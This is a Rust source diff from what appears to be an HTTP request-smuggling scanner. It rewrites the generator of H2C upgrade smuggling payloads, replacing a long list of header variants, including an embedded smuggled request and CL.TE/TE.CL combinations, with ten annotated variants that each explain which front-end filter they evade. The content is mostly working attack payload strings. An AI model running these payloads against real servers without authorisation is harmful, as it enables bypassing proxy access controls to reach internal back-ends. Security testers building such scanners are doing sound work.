@@ -1,9 +1,71 @@
-use super::{format_cookies, format_custom_headers};
+use super::{PayloadTier, format_cookies, format_custom_headers};
 
-/// Generate H2C (HTTP/2 Cleartext) smuggling attack payloads
-/// H2C smuggling exploits discrepancies in how proxies handle HTTP/1.1 to HTTP/2 upgrade requests
-/// Reference: https://bishopfox.com/blog/h2c-smuggling-request
+/// Value of the `HTTP2-Settings` header: the SETTINGS payload
+/// MAX_CONCURRENT_STREAMS=100, INITIAL_WINDOW_SIZE=2^30, ENABLE_PUSH=0 as
+/// base64url. [`crate::h2c`] repeats these settings in its SETTINGS frame.
+const HTTP2_SETTINGS: &str = "AAMAAABkAARAAAAAAAIAAAAA";
+
+/// Upgrade requests that differ in how a front-end treats them. Spelling
+/// variations that every parser folds together (letter case or order of the
+/// `Connection` tokens, spaces after a colon, other SETTINGS values) are left out.
+const CORE_VARIANTS: [&str; 6] = [
+    // As RFC 7540 §3.2 has it. Reaches the back-end through a front-end that
+    // forwards all headers, hop-by-hop ones included.
+    "Connection: Upgrade, HTTP2-Settings\r\nUpgrade: h2c\r\nHTTP2-Settings: {settings}\r\n",
+    // A front-end that drops every header named in `Connection`, then restores
+    // `Upgrade` itself, only passes HTTP2-Settings on when it is not named.
+    "Connection: Upgrade\r\nUpgrade: h2c\r\nHTTP2-Settings: {settings}\r\n",
+    // No HTTP2-Settings at all: passes a filter that looks for it, and lenient
+    // back-ends accept the upgrade without it.
+    "Connection: Upgrade\r\nUpgrade: h2c\r\n",
+    // Passes a filter that matches the header name in its usual spelling only.
+    "Connection: Upgrade, http2-settings\r\nUpgrade: h2c\r\nhttp2-settings: {settings}\r\n",
+    // Passes a filter that compares the protocol name case-sensitively.
+    "Connection: Upgrade, HTTP2-Settings\r\nUpgrade: H2C\r\nHTTP2-Settings: {settings}\r\n",
+    // Passes an allowlist that only looks for `websocket`, and a filter for
+    // exactly `h2c`. The back-end picks the protocol it knows from the list.
+    "Connection: Upgrade, HTTP2-Settings\r\nUpgrade: websocket, h2c\r\nHTTP2-Settings: {settings}\r\n",
+];
+
+/// Less likely ways past a front-end, for `--thorough`.
+const EXTRA_VARIANTS: [&str; 4] = [
+    // The list as two header lines: a filter may inspect only one of them.
+    "Connection: Upgrade, HTTP2-Settings\r\nUpgrade: websocket\r\nUpgrade: h2c\r\nHTTP2-Settings: {settings}\r\n",
+    // A front-end that does not recognize this as `Upgrade` neither filters nor
+    // drops it.
+    "Connection: Upgrade, HTTP2-Settings\r\nUpgrade : h2c\r\nHTTP2-Settings: {settings}\r\n",
+    // Passes a filter that expects a space after the colon.
+    "Connection: Upgrade, HTTP2-Settings\r\nUpgrade:\th2c\r\nHTTP2-Settings: {settings}\r\n",
+    // Not an upgrade for the front-end, unless it adds `Connection: upgrade` to
+    // every request it forwards, as many WebSocket configurations do.
+    "Upgrade: h2c\r\nHTTP2-Settings: {settings}\r\n",
+];
+
+/// Generate every h2c upgrade request. See [`get_h2c_payloads_for`].
 pub fn get_h2c_payloads(
+    path: &str,
+    host: &str,
+    method: &str,
+    custom_headers: &[String],
+    cookies: &[String],
+) -> Vec<String> {
+    get_h2c_payloads_for(
+        PayloadTier::Full,
+        path,
+        host,
+        method,
+        custom_headers,
+        cookies,
+    )
+}
+
+/// Generate the HTTP/1.1 requests that ask for an upgrade to cleartext HTTP/2.
+///
+/// Each is complete and unambiguously framed; [`crate::h2c`] judges them by the
+/// HTTP/2 connection behind a `101` answer, not by timing.
+/// Reference: <https://bishopfox.com/blog/h2c-smuggling-request>
+pub fn get_h2c_payloads_for(
+    tier: PayloadTier,
     path: &str,
     host: &str,
     method: &str,
@@ -12,105 +74,24 @@ pub fn get_h2c_payloads(
 ) -> Vec<String> {
     let custom_header_str = format_custom_headers(custom_headers);
     let cookie_str = format_cookies(cookies);
+    let extra: &[&str] = match tier {
+        PayloadTier::Core => &[],
+        PayloadTier::Full => &EXTRA_VARIANTS,
+    };
 
-    // Shared request head (request line, Host, custom headers, cookies). Every
-    // payload but the last (which reorders HTTP2-Settings above Host) starts here;
-    // `push` appends the upgrade/body tail that distinguishes each one.
-    let head =
-        format!("{method} {path} HTTP/1.1\r\nHost: {host}\r\n{custom_header_str}{cookie_str}");
-    let mut payloads = Vec::with_capacity(16);
-    let mut push = |rest: &str| payloads.push(format!("{head}{rest}"));
-
-    // Basic H2C upgrade request
-    // The front-end may not process the upgrade, but the back-end might
-    push(
-        "Connection: Upgrade, HTTP2-Settings\r\nUpgrade: h2c\r\n\
-         HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA\r\nContent-Length: 0\r\n\r\n",
-    );
-
-    // H2C upgrade with smuggled request (using Content-Length discrepancy)
-    push(
-        "Connection: Upgrade, HTTP2-Settings\r\nUpgrade: h2c\r\n\
-         HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA\r\nContent-Length: 30\r\n\r\n\
-         GET /smuggled HTTP/1.1\r\nFoo: x",
-    );
-
-    // H2C upgrade with different Connection header variations
-    let connection_variations = [
-        "Connection: Upgrade, HTTP2-Settings, close",
-        "Connection: Upgrade,HTTP2-Settings",
-        "Connection: Upgrade, HTTP2-Settings, keep-alive",
-        "Connection: HTTP2-Settings, Upgrade",
-        "Connection: upgrade, http2-settings", // lowercase
-        "Connection: UPGRADE, HTTP2-SETTINGS", // uppercase
-    ];
-    for conn_header in connection_variations {
-        push(&format!(
-            "{conn_header}\r\nUpgrade: h2c\r\n\
-             HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA\r\nContent-Length: 0\r\n\r\n"
-        ));
-    }
-
-    // Upgrade header variations
-    let upgrade_variations = [
-        "Upgrade: h2c",
-        "Upgrade: H2C",           // uppercase
-        "Upgrade: h2c, http/1.1", // multiple protocols
-        "Upgrade: http/1.1, h2c", // reversed order
-        " Upgrade: h2c",          // space prefix
-        "Upgrade : h2c",          // space before colon
-        "Upgrade:\th2c",          // tab after colon
-    ];
-    for upgrade_header in upgrade_variations {
-        push(&format!(
-            "Connection: Upgrade, HTTP2-Settings\r\n{upgrade_header}\r\n\
-             HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA\r\nContent-Length: 0\r\n\r\n"
-        ));
-    }
-
-    // HTTP2-Settings header variations (different base64 encoded SETTINGS frames)
-    let http2_settings_variations = [
-        "HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA",  // default
-        "HTTP2-Settings: AAQAAP__",                  // minimal settings
-        "HTTP2-Settings: AAMAAABkAAQAAP__AAIAAAAA",  // alternate settings
-        "http2-settings: AAMAAABkAARAAAAAAAIAAAAA",  // lowercase
-        "HTTP2-SETTINGS: AAMAAABkAARAAAAAAAIAAAAA",  // uppercase
-        "HTTP2-Settings:AAMAAABkAARAAAAAAAIAAAAA",   // no space
-        " HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA", // space prefix
-    ];
-    for settings_header in http2_settings_variations {
-        push(&format!(
-            "Connection: Upgrade, HTTP2-Settings\r\nUpgrade: h2c\r\n\
-             {settings_header}\r\nContent-Length: 0\r\n\r\n"
-        ));
-    }
-
-    // H2C with Transfer-Encoding (combining H2C with CL.TE techniques)
-    push(
-        "Connection: Upgrade, HTTP2-Settings\r\nUpgrade: h2c\r\n\
-         HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA\r\nContent-Length: 6\r\n\
-         Transfer-Encoding: chunked\r\n\r\n0\r\n\r\nG",
-    );
-
-    // H2C with chunked encoding (combining H2C with TE.CL techniques)
-    push(
-        "Connection: Upgrade, HTTP2-Settings\r\nUpgrade: h2c\r\n\
-         HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA\r\nTransfer-Encoding: chunked\r\n\
-         Content-Length: 4\r\n\r\n1\r\nA\r\n0\r\n\r\n",
-    );
-
-    // Double upgrade headers (upgrade obfuscation similar to TE.TE)
-    push(
-        "Connection: Upgrade, HTTP2-Settings\r\nUpgrade: h2c\r\nUpgrade: http/1.1\r\n\
-         HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA\r\nContent-Length: 0\r\n\r\n",
-    );
-
-    // H2C with different HTTP2-Settings positions (HTTP2-Settings before Host)
-    payloads.push(format!(
-        "{method} {path} HTTP/1.1\r\nHTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA\r\n\
-         Host: {host}\r\n{custom_header_str}{cookie_str}\
-         Connection: Upgrade, HTTP2-Settings\r\nUpgrade: h2c\r\nContent-Length: 0\r\n\r\n"
-    ));
-
-    payloads
+    CORE_VARIANTS
+        .iter()
+        .chain(extra)
+        .map(|variant| {
+            let upgrade = variant.replace("{settings}", HTTP2_SETTINGS);
+            format!(
+                "{method} {path} HTTP/1.1\r\n\
+                 Host: {host}\r\n\
+                 {custom_header_str}\
+                 {cookie_str}\
+                 {upgrade}\
+                 Content-Length: 0\r\n\r\n"
+            )
+        })
+        .collect()
 }
